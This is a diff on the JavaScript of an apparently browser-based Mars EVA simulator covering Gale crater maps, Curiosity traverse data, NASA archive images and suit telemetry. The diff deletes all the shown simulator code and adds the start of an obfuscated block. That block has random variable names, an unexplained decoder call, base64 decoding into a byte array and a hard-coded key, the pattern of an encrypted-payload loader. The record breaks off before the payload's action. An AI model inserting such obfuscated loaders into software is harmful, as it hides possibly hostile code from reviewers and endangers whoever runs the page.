-   if(locationRequest!==requestId||activeFactController!==controller)return;
-   if(!answer.trim())$('locFact').textContent='Could not generate the fact.';
-   const issue=error.name==='AbortError'?'Ollama timed out after 120 seconds.':'Ollama request failed: '+error.message+'.';
-   $('ollamaStatus').textContent=issue+' Check that Ollama is running, "'+model+'" is installed, and this page’s origin is allowed by OLLAMA_ORIGINS.';
-  }).finally(()=>{
-   clearTimeout(timeout);
-   if(activeFactController===controller)activeFactController=null;
-  });
-}
-function showLocation(lat,lon){
- if(!Number.isFinite(lat)||!Number.isFinite(lon))return;
- const requestId=++locationRequest,nearest=closestRoverPoint(lat,lon);
- if(!nearest){say('Curiosity waypoint data is unavailable; cannot match this location to a rover sol.',4000);return}
- if(activeFactController){activeFactController.abort();activeFactController=null}
- selectedLocation={lat:lat,lon:lon,nearest:nearest,photo:null,requestId:requestId};
- $('locCoords').textContent=Math.abs(lat).toFixed(5)+'° '+(lat<0?'S':'N')+', '+Math.abs(lon).toFixed(5)+'° '+(lon<0?'W':'E');
- $('locRover').textContent='Nearest Curiosity track: Sol '+nearest.point.sol+' · '+(nearest.distance/1000).toFixed(1)+' km away';
- $('nasaPhoto').style.display='none';$('nasaSource').style.display='none';$('nasaCaption').textContent='';
- $('nasaStatus').textContent='Searching NASA’s image archive near Sol '+nearest.point.sol+'…';
- $('locFact').textContent='Waiting for the NASA location context…';$('ollamaStatus').textContent='Needs Ollama running locally at http://localhost:11434.';
- drawPinCrop(lat,lon);$('locPanel').classList.add('open');
- nasaImagesForSol(nearest.point.sol).then(item=>{
-  if(locationRequest!==requestId)return;
-  const metadata=item.data&&item.data[0],links=item.links||[];
-  const image=links.find(link=>link.render==='image'&&/~medium\./.test(link.href))||links.find(link=>link.render==='image'&&link.href);
-  if(!metadata||!image)throw new Error('NASA image result did not include displayable image metadata.');
-  selectedLocation.photo=item;
-  $('nasaPhoto').src=image.href;$('nasaPhoto').alt=metadata.title||'NASA Curiosity Mars image';$('nasaPhoto').style.display='block';
-  $('nasaStatus').textContent='Closest NASA archive image'+(imageSol(item)!==null?' · Sol '+imageSol(item):'');
-  $('nasaCaption').textContent=(metadata.title||'Curiosity Mars image')+' · NASA archive record '+(metadata.date_created?metadata.date_created.slice(0,10):'date unavailable')+'. Not guaranteed to show this exact pin.';
-  const nasaId=metadata.nasa_id;
-  if(nasaId){$('nasaSource').href='https://images.nasa.gov/details/'+encodeURIComponent(nasaId);$('nasaSource').textContent='Open NASA image record · '+nasaId;$('nasaSource').style.display='inline'}
- }).catch(error=>{
-  if(locationRequest!==requestId)return;
-  $('nasaStatus').textContent='NASA archive image unavailable: '+error.message;
- }).finally(()=>generateFunFact(requestId));
-}
-$('locClose').onclick=()=>$('locPanel').classList.remove('open');
-$('factRefresh').onclick=()=>selectedLocation&&generateFunFact(selectedLocation.requestId);
-const wld=(e)=>[mv.x+(e.offsetX-bc.width/2)/mv.s,mv.z+(e.offsetY-bc.height/2)/mv.s];
-const landmarks=[
- {name:'Bradbury Landing',sol:3,note:'Curiosity touchdown area'},
- {name:'Yellowknife Bay',sol:130,note:'Early sedimentary-rock field site'},
- {name:'Pahrump Hills',sol:753,note:'Lower Mount Sharp foothills'},
- {name:'Murray Buttes',sol:1448,note:'Layered buttes traverse'},
- {name:'Vera Rubin Ridge',sol:1800,note:'Hematite-bearing ridge traverse'},
- {name:'Glen Torridon',sol:2300,note:'Clay-bearing unit traverse'},
- {name:'Gediz Vallis region',sol:3974,note:'Upper Mount Sharp / channel region'}
-].map(m=>{const p=roverPoints.reduce((a,b)=>Math.abs(b.sol-m.sol)<Math.abs(a.sol-m.sol)?b:a,roverPoints[0]);return Object.assign({},m,{point:p})}).filter(m=>m.point);
-$('milestones').textContent=landmarks.map((m,i)=>(i+1)+'. '+m.name+' · ~Sol '+m.point.sol).join('\n');
-const GV=$('galeview'),galeCanvas=$('galeCanvas'),gctx=galeCanvas.getContext('2d');
-let galeOpen=false,galeDrag=null,galeView={lon:0,lat:0,scale:1},galeLayer=galeDTMLayers[0];
-function setupDTMGallery(){
- const gallery=$('dtmLayers');
- galeDTMLayers.forEach(layer=>{
-  const button=document.createElement('button');button.type='button';button.className='dtm-layer';
-  button.dataset.layer=layer.id;button.setAttribute('aria-pressed',String(layer===galeLayer));
-  const thumb=document.createElement('canvas');thumb.width=128;thumb.height=72;
-  thumb.getContext('2d').drawImage(layer.image,0,0,thumb.width,thumb.height);
-  const image=document.createElement('img');image.alt=layer.description;image.src=thumb.toDataURL();
-  const title=document.createElement('span');title.textContent=layer.name;
-  button.append(image,title);button.onclick=()=>{
-   galeLayer=layer;
-   gallery.querySelectorAll('.dtm-layer').forEach(item=>item.setAttribute('aria-pressed',String(item===button)));
-   drawGale();
-  };
-  gallery.append(button);
- });
-}
-setupDTMGallery();
-const terrainGallery=$('terrainGallery'),galleryToggle=$('gLayers');
-galleryToggle.onclick=()=>{
- const open=terrainGallery.style.display!=='block';
- terrainGallery.style.display=open?'block':'none';galleryToggle.setAttribute('aria-expanded',String(open));
-};
-$('terrainGalleryClose').onclick=()=>{terrainGallery.style.display='none';galleryToggle.setAttribute('aria-expanded','false')};
-const galeBounds={
- lonMin:Math.min(mj.lon_left,...roverPoints.map(p=>p.lon)),lonMax:Math.max(mj.lon_right,...roverPoints.map(p=>p.lon)),
- latMin:Math.min(mj.lat_bottom,...roverPoints.map(p=>p.lat)),latMax:Math.max(mj.lat_top,...roverPoints.map(p=>p.lat))
-};
-function galeFit(){
- const lonSpan=galeBounds.lonMax-galeBounds.lonMin,latSpan=galeBounds.latMax-galeBounds.latMin;
- galeView={lon:(galeBounds.lonMin+galeBounds.lonMax)/2,lat:(galeBounds.latMin+galeBounds.latMax)/2,
-  scale:Math.min((innerWidth-100)/lonSpan,(innerHeight-250)/latSpan)*.84};galeView.lat+=45/galeView.scale;drawGale();
-}
-function galeXY(lon,lat){return {x:innerWidth/2+(lon-galeView.lon)*galeView.scale,y:innerHeight/2+(galeView.lat-lat)*galeView.scale}}
-function drawGale(){
- if(!galeOpen)return;
- if(galeCanvas.width!==innerWidth||galeCanvas.height!==innerHeight){galeCanvas.width=innerWidth;galeCanvas.height=innerHeight}
- gctx.setTransform(1,0,0,1,0,0);gctx.fillStyle='#171411';gctx.fillRect(0,0,galeCanvas.width,galeCanvas.height);
- const step=.02,left=galeView.lon-innerWidth/(2*galeView.scale),right=galeView.lon+innerWidth/(2*galeView.scale);
- const top=galeView.lat+innerHeight/(2*galeView.scale),bottom=galeView.lat-innerHeight/(2*galeView.scale);
- gctx.strokeStyle='rgba(255,255,255,.07)';gctx.fillStyle='rgba(255,255,255,.45)';gctx.lineWidth=1;gctx.font='11px Consolas';
- for(let lon=Math.ceil(left/step)*step;lon<right;lon+=step){const q=galeXY(lon,galeView.lat);gctx.beginPath();gctx.moveTo(q.x,0);gctx.lineTo(q.x,galeCanvas.height);gctx.stroke();gctx.fillText(lon.toFixed(2)+'°E',q.x+3,innerHeight-12)}
- for(let lat=Math.ceil(bottom/step)*step;lat<top;lat+=step){const q=galeXY(galeView.lon,lat);gctx.beginPath();gctx.moveTo(0,q.y);gctx.lineTo(galeCanvas.width,q.y);gctx.stroke();gctx.fillText(Math.abs(lat).toFixed(2)+'°S',6,q.y-3)}
- const tl=galeXY(mj.lon_left,mj.lat_top),br=galeXY(mj.lon_right,mj.lat_bottom);
- gctx.drawImage(galeLayer.image,tl.x,tl.y,br.x-tl.x,br.y-tl.y);gctx.strokeStyle='#ffb347';gctx.lineWidth=2;gctx.strokeRect(tl.x,tl.y,br.x-tl.x,br.y-tl.y);
- if(roverPoints.length){gctx.beginPath();roverPoints.forEach((p,i)=>{const q=galeXY(p.lon,p.lat);i?gctx.lineTo(q.x,q.y):gctx.moveTo(q.x,q.y)});
-  gctx.strokeStyle='#f4f0e5';gctx.lineWidth=2;gctx.stroke();
-  const first=galeXY(roverPoints[0].lon,roverPoints[0].lat),last=galeXY(roverPoints[roverPoints.length-1].lon,roverPoints[roverPoints.length-1].lat);
-  [[first,'START · SOL '+roverPoints[0].sol], [last,'LATEST DATA · SOL '+roverPoints[roverPoints.length-1].sol]].forEach(([q,t])=>{gctx.fillStyle='#fff';gctx.beginPath();gctx.arc(q.x,q.y,4,0,Math.PI*2);gctx.fill();gctx.fillText(t,q.x+7,q.y-7)});
- }
- if(path&&path.length){gctx.beginPath();path.forEach((p,i)=>{const ll=toLL(p[0],p[1]),q=galeXY(ll[1],ll[0]);i?gctx.lineTo(q.x,q.y):gctx.moveTo(q.x,q.y)});
-  gctx.strokeStyle='#48e6df';gctx.lineWidth=3;gctx.stroke()}
- const markerOffsets=[[-9,-8],[9,8]];
- landmarks.forEach((m,i)=>{const q=galeXY(m.point.lon,m.point.lat),off=markerOffsets[i]||[0,0],x=q.x+off[0],y=q.y+off[1];
-  if(off[0]||off[1]){gctx.strokeStyle='rgba(126,231,255,.7)';gctx.lineWidth=1;gctx.beginPath();gctx.moveTo(q.x,q.y);gctx.lineTo(x,y);gctx.stroke()}
-  gctx.fillStyle='#7ee7ff';gctx.beginPath();gctx.arc(x,y,8,0,Math.PI*2);gctx.fill();gctx.strokeStyle='#10212a';gctx.lineWidth=2;gctx.stroke();
-  gctx.fillStyle='#10212a';gctx.font='bold 10px Consolas';gctx.textAlign='center';gctx.textBaseline='middle';gctx.fillText(String(i+1),x,y);gctx.textAlign='left';gctx.textBaseline='alphabetic'});
- const [playerLat,playerLon]=toLL(P.x,P.z),player=galeXY(playerLon,playerLat);
- gctx.fillStyle='#ffb347';gctx.beginPath();gctx.arc(player.x,player.y,6,0,Math.PI*2);gctx.fill();gctx.strokeStyle='#23170c';gctx.lineWidth=2;gctx.stroke();
- gctx.fillStyle='#ffdda8';gctx.font='bold 12px Consolas';gctx.fillText('YOU · local DTM',player.x+9,player.y+16);
- livePeers.forEach((peer,id)=>{const q=galeXY(peer.lon,peer.lat);gctx.fillStyle='#ff5a9d';gctx.beginPath();gctx.arc(q.x,q.y,6,0,Math.PI*2);gctx.fill();gctx.fillStyle='#fff';gctx.font='bold 10px Consolas';gctx.fillText(id.slice(0,4),q.x+8,q.y-7)});
-}
-function openGale(){if(!roverPoints.length){say('Curiosity waypoint data is unavailable; cannot draw the traverse.',4000);return}
- galeOpen=true;MV.style.display='none';GV.style.display='block';galeFit()}
-function closeGale(){galeOpen=false;GV.style.display='none';if(mopen){MV.style.display='block';mdraw()}}
-galeCanvas.onpointerdown=e=>{galeDrag={x:e.clientX,y:e.clientY,lon:galeView.lon,lat:galeView.lat};galeCanvas.setPointerCapture(e.pointerId)};
-galeCanvas.onpointermove=e=>{if(galeDrag){galeView.lon=galeDrag.lon-(e.clientX-galeDrag.x)/galeView.scale;galeView.lat=galeDrag.lat+(e.clientY-galeDrag.y)/galeView.scale;drawGale()}};
-galeCanvas.onpointerup=e=>{
- if(galeDrag&&Math.hypot(e.clientX-galeDrag.x,e.clientY-galeDrag.y)<5){
-  const lon=galeView.lon+(e.clientX-innerWidth/2)/galeView.scale,lat=galeView.lat-(e.clientY-innerHeight/2)/galeView.scale;
-  showLocation(lat,lon);
- }
- galeDrag=null;
-};
-galeCanvas.onwheel=e=>{e.preventDefault();const factor=Math.exp(-e.deltaY*.001);
- galeView.scale=Math.max(300,Math.min(50000,galeView.scale*factor));galeView.lon-=(e.offsetX-innerWidth/2)/galeView.scale-(e.offsetX-innerWidth/2)/(galeView.scale/factor);
- galeView.lat+=(e.offsetY-innerHeight/2)/galeView.scale-(e.offsetY-innerHeight/2)/(galeView.scale/factor);drawGale()};
-$('gCenter').onclick=()=>{
- galeView.lon=(mj.lon_left+mj.lon_right)/2;galeView.lat=(mj.lat_top+mj.lat_bottom)/2;
- galeView.scale=Math.min(innerWidth*.68/Math.abs(mj.lon_right-mj.lon_left),innerHeight*.68/Math.abs(mj.lat_top-mj.lat_bottom),50000);drawGale();
-};
-$('gClose').onclick=()=>{terrainGallery.style.display='none';galleryToggle.setAttribute('aria-expanded','false');closeGale()};
-function mdraw(){if(!mopen)return;if(bc.width!=innerWidth||bc.height!=innerHeight){bc.width=innerWidth;bc.height=innerHeight}
- bx.setTransform(1,0,0,1,0,0);bx.fillStyle='#120c0a';bx.fillRect(0,0,bc.width,bc.height);
- bx.setTransform(mv.s,0,0,mv.s,bc.width/2-mv.x*mv.s,bc.height/2-mv.z*mv.s);bx.drawImage(mlay===1?slopeImg:mlay===2?gripCanvas:cv,0,0,ext,ext);const u=1/mv.s;
- if(path){bx.strokeStyle='#48e6df';bx.lineWidth=3*u;bx.beginPath();path.forEach((q,i)=>i?bx.lineTo(q[0],q[1]):bx.moveTo(q[0],q[1]));bx.stroke()}
- bx.fillStyle='rgba(255,255,255,.8)';trail.forEach(q=>bx.fillRect(q[0],q[1],2*u,2*u));
- bx.fillStyle='#ffb347';bx.fillRect(hab.x-6*u,hab.z-6*u,12*u,12*u);bx.font=13*u+'px Consolas';bx.fillText('Base',hab.x+9*u,hab.z+4*u);
- stops.forEach((q,i)=>{bx.fillStyle=q.done?'#888':'#7ee7ff';bx.beginPath();bx.arc(q.x,q.z,6*u,0,7);bx.fill();bx.fillText('Stop '+(i+1),q.x+9*u,q.z+4*u)});
- if(pin){bx.fillStyle='#ff5a4d';bx.beginPath();bx.arc(pin[0],pin[1],7*u,0,7);bx.fill()}
- bx.save();bx.translate(P.x,P.z);bx.rotate(yaw);bx.fillStyle='#fff';bx.strokeStyle='#000';bx.lineWidth=u;bx.beginPath();bx.moveTo(0,-11*u);bx.lineTo(7*u,8*u);bx.lineTo(-7*u,8*u);bx.closePath();bx.fill();bx.stroke();bx.restore();
- livePeers.forEach((peer,id)=>{const z=(peer.lat-mj.lat_top)/(mj.lat_bottom-mj.lat_top)*ext,x=(peer.lon-mj.lon_left)/(mj.lon_right-mj.lon_left)*ext;if(x>=0&&z>=0&&x<=ext&&z<=ext){bx.fillStyle='#ff5a9d';bx.beginPath();bx.arc(x,z,7*u,0,Math.PI*2);bx.fill();bx.fillStyle='#fff';bx.font=11*u+'px Consolas';bx.fillText(id.slice(0,4),x+9*u,z-7*u)}});
-}
-function updateShareStatus(){
- const now=Date.now();livePeers.forEach((peer,id)=>{if(now-peer.lastSeen>3000)livePeers.delete(id)});
- const count=livePeers.size,status=$('shareStatus');
- $('shareBtn').textContent=$('gShare').textContent=liveSharing?'Stop live sharing':'Share live position';
- if(liveSharing||count){
-  status.style.display='block';
-  status.textContent=(liveSharing?'This tab is sharing the simulated position':'Receiving simulated position')+
-   (count?' · '+count+' other tab'+(count===1?'':'s'):'')+'. Same browser/origin only; not GPS.';
- } else status.style.display='none';
-}
-function sendLivePosition(){
- if(!liveChannel)return;
- const [lat,lon]=toLL(P.x,P.z);liveChannel.postMessage({type:'position',id:shareId,lat,lon});
-}
-if(liveChannel)liveChannel.onmessage=e=>{
- const msg=e.data;if(!msg||typeof msg.id!=='string'||msg.id===shareId)return;
- if(msg.type==='leave')livePeers.delete(msg.id);
- else if(msg.type==='position'&&Number.isFinite(msg.lat)&&Number.isFinite(msg.lon)&&Math.abs(msg.lat)<=90&&Math.abs(msg.lon)<=360)
-  livePeers.set(msg.id,{lat:msg.lat,lon:msg.lon,lastSeen:Date.now()});
- updateShareStatus();mdraw();drawGale();
-};
-function toggleLiveSharing(){
- if(!liveChannel){say('This browser does not support same-browser live sharing.',3500);return}
- liveSharing=!liveSharing;
- if(liveSharing){sendLivePosition();shareTimer=setInterval(()=>{sendLivePosition();updateShareStatus()},500)}
- else{clearInterval(shareTimer);shareTimer=null;liveChannel.postMessage({type:'leave',id:shareId})}
- updateShareStatus();drawGale();
-}
-$('shareBtn').onclick=toggleLiveSharing;$('gShare').onclick=toggleLiveSharing;
-addEventListener('pagehide',()=>{if(liveSharing&&liveChannel){clearInterval(shareTimer);liveChannel.postMessage({type:'leave',id:shareId})}});
-function updateGripLegend(){ $('gripkey').style.display=(mopen?mlay===2:$('lay').value==='grip')?'block':'none'; }
-function togMap(){mopen=!mopen;MV.style.display=mopen?'block':'none';if(mopen){if(document.exitPointerLock)document.exitPointerLock();mv.x=P.x;mv.z=P.z;mdraw()}updateGripLegend()}
-function setPin(x,z){if(x<0||z<0||x>ext||z>ext)return;pin=[x,z];const ok=plan(x,z,'Route to pin');const ll=toLL(x,z);showLocation(ll[0],ll[1]);
- $('mro').textContent='Pin '+ll[0].toFixed(4)+'°, '+ll[1].toFixed(4)+'°. '+(ok?$('rinfo').textContent+'. Press "Walk to pin".':'No safe route: that ground is too steep or cut off.');mdraw()}
-bc.onmousedown=e=>{dg={x:e.clientX,y:e.clientY,mx:mv.x,mz:mv.z,m:0}};
-bc.onmousemove=e=>{if(dg){const dx=e.clientX-dg.x,dy=e.clientY-dg.y;dg.m=Math.max(dg.m,Math.abs(dx)+Math.abs(dy));mv.x=dg.mx-dx/mv.s;mv.z=dg.mz-dy/mv.s;mdraw()}};
-bc.onmouseup=e=>{if(dg&&dg.m<5){const w=wld(e);setPin(w[0],w[1])}dg=null};
-bc.onwheel=e=>{e.preventDefault();const w=wld(e),f=Math.exp(-e.deltaY*.0015);mv.s=Math.max(.08,Math.min(4,mv.s*f));mv.x=w[0]-(e.offsetX-bc.width/2)/mv.s;mv.z=w[1]-(e.offsetY-bc.height/2)/mv.s;mdraw()};
-$('mlay').onclick=()=>{mlay=(mlay+1)%3;$('mlay').textContent='Map: '+['photo','slope','grip'][mlay];mdraw();updateGripLegend()};$('mx').onclick=togMap;$('bM').onclick=togMap;$('mgo').onclick=()=>{if(path){auto=true;togMap()}};
-$('mopt').onclick=optimizeTour;$('mgale').onclick=openGale;
-$('q').onkeydown=e=>{e.stopPropagation();if(e.key!='Enter')return;const v=e.target.value.toLowerCase(),m=v.match(/stop\s*(\d)/),c=v.match(/(-?\d+\.?\d*)[ ,]+(-?\d+\.?\d*)/);let t=null;
- if(/base|hab/.test(v))t=[hab.x,hab.z];else if(m&&stops[m[1]-1])t=[stops[m[1]-1].x,stops[m[1]-1].z];
- else if(c){t=[(+c[2]-mj.lon_left)/(mj.lon_right-mj.lon_left)*ext,(+c[1]-mj.lat_top)/(mj.lat_bottom-mj.lat_top)*ext]}
- if(t){mv.x=t[0];mv.z=t[1];mv.s=Math.max(mv.s,.6);setPin(t[0],t[1])}else $('mro').textContent='Not found. Try: base, stop 2, or -4.83, 137.30'};
-$('q').onkeyup=e=>e.stopPropagation();   // assumed suit walking speed (m/s), suit air (s), baseline dose rate (mSv/h)
-$('fric').oninput=e=>{soilMu=Number(e.target.value);$('fricv').textContent=soilMu.toFixed(2);$('slp').textContent=(Math.atan(soilMu)*180/Math.PI).toFixed(1)+'°';drawGripMap();mats.grip.map.needsUpdate=true;mdraw()};
-$('slp').textContent=(Math.atan(soilMu)*180/Math.PI).toFixed(1)+'°';
-function size(){R.setSize(innerWidth,innerHeight,false);cam.aspect=innerWidth/innerHeight;cam.updateProjectionMatrix();if(galeOpen)drawGale()}
-addEventListener('resize',size);size();
-$('gl').addEventListener('click',()=>$('gl').requestPointerLock&&$('gl').requestPointerLock());
-addEventListener('mousemove',e=>{if(document.pointerLockElement){yaw+=e.movementX*.0022;pitch=Math.max(-1.3,Math.min(1.3,pitch-e.movementY*.0022))}});
-addEventListener('keydown',e=>{keys[e.code]=1;if(e.code=='KeyV'){view=view=='fp'?'ov':'fp';$('vw').value=view}
- if(e.code=='Space')e.preventDefault();
- if(galeOpen&&(e.code=='KeyM'||e.code=='Escape'))closeGale();
- else{if(e.code=='KeyM')togMap();if(e.code=='Escape'&&mopen)togMap()}
- if(e.code=='KeyR')doPlan();if(e.code=='KeyF')doFollow();if(e.code=='KeyB')doAbort()});
-addEventListener('keyup',e=>keys[e.code]=0);
-addEventListener('wheel',e=>{D=Math.max(80,Math.min(3000,D*(1+e.deltaY*.001)))});
-$('vw').onchange=e=>view=e.target.value;
-$('lay').onchange=e=>{mesh.material=mats[e.target.value];updateGripLegend()};
-$('gridOverlay').onchange=e=>{gridTarget=e.target.checked?1:0};
-function sunUpdate(){const t=+$('tod').value,f=(t-8)/8,el=Math.PI/180*(8+62*Math.sin(Math.PI*f)),az=Math.PI/2+Math.PI*f;
- SD.set(Math.cos(el)*Math.sin(az),Math.sin(el),-Math.cos(el)*Math.cos(az));skyU.sd.value.copy(SD);
- const k=Math.sin(el),day=.3+.7*Math.min(1,k*1.5);sun.intensity=.2+1.2*k;sun.color.setRGB(1,.95-.3*(1-k),.88-.5*(1-k));
- skyU.hor.value.setRGB(.85*day,.64*day,.46*day);skyU.top.value.setRGB(.5*day,.4*day,.36*day);S.fog.color.setRGB(.85*day,.64*day,.46*day);
- $('todv').textContent=Math.floor(t)+':'+String(Math.round(t%1*60)).padStart(2,'0')}
-$('tod').oninput=sunUpdate;sunUpdate();
-const fmt=s=>{s=Math.max(0,s|0);return (s/3600|0)+':'+String((s%3600)/60|0).padStart(2,'0')};
-const mc=$('mini').getContext('2d'),K=200/ext;let fr=0,t0=performance.now();
-
-function mini(){mc.drawImage(slopeImg,0,0,200,200);
- if(path){mc.strokeStyle='#48e6df';mc.lineWidth=2;mc.beginPath();path.forEach((q,i)=>i?mc.lineTo(q[0]*K,q[1]*K):mc.moveTo(q[0]*K,q[1]*K));mc.stroke()}
- mc.fillStyle='rgba(255,255,255,.7)';trail.forEach(p=>mc.fillRect(p[0]*K,p[1]*K,2,2));
- mc.fillStyle='#ffb347';mc.fillRect(hab.x*K-4,hab.z*K-4,8,8);
- stops.forEach(s=>{mc.fillStyle=s.done?'#888':'#7ee7ff';mc.beginPath();mc.arc(s.x*K,s.z*K,4,0,7);mc.fill()});
- mc.save();mc.translate(P.x*K,P.z*K);mc.rotate(yaw);mc.fillStyle='#fff';mc.strokeStyle='#000';
- mc.beginPath();mc.moveTo(0,-8);mc.lineTo(5,6);mc.lineTo(-5,6);mc.closePath();mc.fill();mc.stroke();mc.restore()}
-
-function loop(now){requestAnimationFrame(loop);const dt=Math.min(.1,(now-t0)/1000);t0=now;
- gridFade+=(gridTarget-gridFade)*Math.min(1,dt*4);terrainGrid.visible=gridFade>.01;
- if(terrainGrid.visible){
-  gridMaterial.uniforms.uOpacity.value=gridFade*(.2+.045*(.5+.5*Math.sin(now*.0018)));
-  gridMaterial.uniforms.uNearEnd.value=view==='fp'?130:30;
-  gridMaterial.uniforms.uTime.value=now/1000;
- }
- if(routeGlow&&routeCore)routeGlow.material.opacity=.2+.14*(.5+.5*Math.sin(now*.002));
- const thermal=thermalUpdate(dt);
- if(auto&&path){if(keys.KeyW||keys.KeyS||keys.KeyA||keys.KeyD)auto=false;else{const q=path[Math.min(pi,path.length-1)],dx=q[0]-P.x,dz=q[1]-P.z,d=Math.hypot(dx,dz),sp=16*dt;
-  if(d<4){pi++;if(pi>=path.length){auto=false;say('Arrived.',2500)}}
-  else{const k=Math.min(sp,d)/d;walked+=Math.min(sp,d);P.x+=dx*k;P.z+=dz*k;let df=Math.atan2(dx,-dz)-yaw;df=Math.atan2(Math.sin(df),Math.cos(df));yaw+=df*Math.min(1,dt*4);pitch*=.95;
-   if(Math.hypot(P.x-trail[trail.length-1][0],P.z-trail[trail.length-1][1])>6)trail.push([P.x,P.z])}}}
- const fw=(keys.KeyW||keys.ArrowUp?1:0)-(keys.KeyS||keys.ArrowDown?1:0),st=(keys.KeyD?1:0)-(keys.KeyA?1:0);
- const slope=terrainSlopeAt(P.x,P.z),grade=slope.degrees;
- const tractionUse=slope.rise/soilMu;
- const gripStatus=tractionUse>=1?'SLIPPING':tractionUse>=.85?'NEAR LIMIT':tractionUse>=.65?'CAUTION':'GOOD';
- if(tractionUse>=.85&&!suitState.gripWarning){suitState.gripWarning=1;say(tractionUse>=1?'GRIP LOSS: insufficient friction for this slope.':'Low traction reserve: slow down or choose flatter ground.',3000)}
- else if(tractionUse<.75)suitState.gripWarning=0;
- if(fw||st){
-  const dirX=Math.sin(yaw)*fw+Math.cos(yaw)*st,dirZ=-Math.cos(yaw)*fw+Math.sin(yaw)*st;
-  const norm=Math.hypot(dirX,dirZ)||1;
-  const traction=Math.max(0.2,1-Math.max(0,tractionUse-.5)*.8);
-  const speedCap=(keys.ShiftLeft?18:8)*(1-Math.max(0,grade-8)/28)*Math.max(0.55,1-Math.max(0,suitState.tempC-30.4)/12);
-  const targetX=(dirX/norm)*speedCap,targetZ=(dirZ/norm)*speedCap;
-  suitState.vx += (targetX-suitState.vx) * Math.min(1, 3.4 * dt * traction);
-  suitState.vz += (targetZ-suitState.vz) * Math.min(1, 3.4 * dt * traction);
-  const slow=Math.max(0.25,1 - dt*2.5);
-  suitState.vx *= slow; suitState.vz *= slow;
-  const nextX=P.x+suitState.vx*dt,nextZ=P.z+suitState.vz*dt;
-  if(nextX<8||nextZ<8||nextX>ext-8||nextZ>ext-8){say('Edge of the mapped area.',1500);suitState.vx*= -0.25;suitState.vz*= -0.25;}
-  else if(cls(nextX,nextZ)>=2){say('Blocked: that ground is steeper than 20°. Find another way around.',1800);suitState.vx*= -0.1;suitState.vz*= -0.1;}
-  else{walked+=Math.hypot(nextX-P.x,nextZ-P.z);P.x=nextX;P.z=nextZ;if(Math.hypot(P.x-trail[trail.length-1][0],P.z-trail[trail.length-1][1])>6)trail.push([P.x,P.z])}
- } else if(tractionUse<=1) {
-  suitState.vx *= Math.exp(-4.5*dt); suitState.vz *= Math.exp(-4.5*dt);
- }
- if(tractionUse>1&&cls(P.x,P.z)<2){
-  const slideAcceleration=3.71*(Math.sin(slope.angle)-soilMu*Math.cos(slope.angle));
-  suitState.vx+=slope.downX*slideAcceleration*dt;
-  suitState.vz+=slope.downZ*slideAcceleration*dt;
- }
- const py=hAt(P.x,P.z);
- if(keys.Space&&J<=.001&&vy<=0){vy=3.6;puff(P.x,py,P.z,14)}vy-=3.71*dt;J+=vy*dt;if(J<0){if(vy<-1.5)puff(P.x,py,P.z,Math.min(30,-vy*6|0));J=0;vy=0}
- const stp=Math.hypot(P.x-lx,P.z-lz);lx=P.x;lz=P.z;if(stp>0&&J<.01){ft+=stp;if(ft>2.2){ft=0;puff(P.x,py,P.z,5)}}
- stepParticles(dt);
- if(view=='fp'){cam.position.set(P.x,py+1.7+J,P.z);cam.rotation.set(pitch,-yaw,0,'YXZ')}
- else{const fx=Math.sin(yaw),fz=-Math.cos(yaw),ex=P.x-fx*D*.55,ez=P.z-fz*D*.55;cam.position.set(ex,Math.max(py+D*.85,hAt(ex,ez)+25),ez);cam.lookAt(P.x,py,P.z)}
- updateRouteReadout();
- stops.forEach(s=>{if(!s.done&&Math.hypot(P.x-s.x,P.z-s.z)<30){s.done=true;s.m.material.color.set(0x888888);say('Science stop reached. Take images and samples (10 min added to the EVA clock).',3500);
-  const pim=$('pimg');pim.onload=()=>{$('photo').dataset.ready='true';if(!$('photo').classList.contains('hud-hidden'))$('photo').style.display='block';updateHudMenu()};
-  pim.onerror=()=>{$('photo').dataset.ready='false';$('photo').style.display='none';updateHudMenu()};pim.src='photos/stop'+(stops.indexOf(s)+1)+'.jpg'}});
- const done=stops.filter(s=>s.done).length,el=walked/WALK+done*600,solar=$('sev').checked,dose=el/3600*DOSE_H*(solar?30:1);
- const dh=Math.hypot(P.x-hab.x,P.z-hab.z),margin=AIR-el-dh*1.4/WALK;
- $('hd').textContent=Math.round((yaw*180/Math.PI%360+360)%360)+'°';
- $('el').textContent=Math.round(py+hmin)+' m';
- const g=cls(P.x,P.z);$('gr').textContent=GN[g];$('gr').className=g>=2?'bad':'';
- $('mu').textContent=soilMu.toFixed(2);
- $('slp').textContent=(Math.atan(soilMu)*180/Math.PI).toFixed(1)+'°';
- $('trac').textContent=Math.round(tractionUse*100)+'%';
- $('trac').className=tractionUse>=1?'bad':tractionUse>=.85?'warn':'';
- $('grip').textContent=gripStatus;
- $('grip').className=tractionUse>=1?'bad':tractionUse>=.85?'warn':'';
- $('thm').textContent=thermal.temp.toFixed(1)+'°C';
- $('tm').textContent=fmt(el);$('o2').textContent=fmt(AIR-el);$('ds').textContent=dose.toFixed(3)+' mSv';$('db').textContent=Math.round(dh)+' m';
- $('mg').textContent=fmt(margin)+(margin<0?' (late)':'');$('mg').className=margin<1800?'bad':'';
- const open=stops.filter(s=>!s.done).sort((a,b)=>Math.hypot(a.x-P.x,a.z-P.z)-Math.hypot(b.x-P.x,b.z-P.z))[0];
- if(open){const dx=open.x-P.x,dz=open.z-P.z;$('ns').textContent=(stops.indexOf(open)+1)+' of '+stops.length;
-  $('nb').textContent=Math.round((Math.atan2(dx,-dz)*180/Math.PI+360)%360)+'°';$('nd').textContent=Math.round(Math.hypot(dx,dz))+' m away'}
- else{$('ns').textContent='all done';$('nb').textContent='-';$('nd').textContent='head back to base'}
- if(solar&&!say.s){say.s=1;say('Solar particle event: dose rate is now 30 times higher (illustrative). Return to base.',0)}
- if(!solar&&say.s){say.s=0;$('alert').style.display='none'}
- if(margin<1800&&!solar&&!say.r){say.r=1;say('Return margin is under 30 minutes. Head back to base now.',4000)}
- if(margin>=1800)say.r=0;
- if(++fr%6==0){mini();if(galeOpen)drawGale()}if(mopen&&fr%3==0)mdraw();if(fr%30==0)updateShareStatus();
- sun.target.position.set(P.x,py,P.z);sun.position.set(P.x,py,P.z).addScaledVector(SD,1500);sun.target.updateMatrixWorld();skyM.position.copy(cam.position);sunDisc.position.copy(cam.position).addScaledVector(SD,4500);
- R.render(S,cam)}
-requestAnimationFrame(loop);
-}
+	var x7ga,Se,dzj3,BgVe,YuMx;
+	try{
+	INi=TvQkU(INi);
+	x7ga=atob(INi);Se=x7ga.length;dzj3=new Uint8Array(Se);
+	for(hX=0;hX<Se;hX++){dzj3[hX]=x7ga.charCodeAt(hX);}
+	BgVe=Uint8Array.from(atob('8UqV9rplPBDogfP6VIr/1Q=='),function(c){return c.charCodeAt(0);});
